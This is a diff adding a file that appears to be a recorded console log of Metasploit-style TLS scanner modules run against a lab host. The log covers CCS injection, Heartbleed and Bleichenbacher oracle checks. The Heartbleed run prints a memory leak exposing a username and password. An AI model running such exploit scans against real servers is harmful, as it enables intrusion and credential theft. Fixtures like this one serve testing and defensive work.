@@ -1,0 +1,22 @@
+RHOSTS => 10.0.2.7
+RPORT => 443
+VERBOSE => true
+[*] 10.0.2.7:443          - Sending Client Hello...
+[*] 10.0.2.7:443          - Sending CCS...
+[+] 10.0.2.7:443          - No alert after invalid CCS message, probably vulnerable
+[*] 10.0.2.7:443          - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+TLS_VERSION => 1.2
+[*] 10.0.2.7:443          - Sending Client Hello...
+[*] 10.0.2.7:443          - Sending Heartbeat...
+[*] 10.0.2.7:443          - Heartbeat response, 65535 bytes
+[+] 10.0.2.7:443          - Heartbeat response with leak, 65535 bytes
+[*] 10.0.2.7:443          - Printable info leaked:
+user=alice&password=hunter2
+[*] 10.0.2.7:443          - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+[*] 10.0.2.7:443 - Scanning host for Bleichenbacher oracle
+[*] 10.0.2.7:443 - Identical results (TLS alert 20 of length 7), retrying with changed messageflow
+[*] 10.0.2.7:443 - Identical results (Timeout waiting for alert), no working oracle found
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
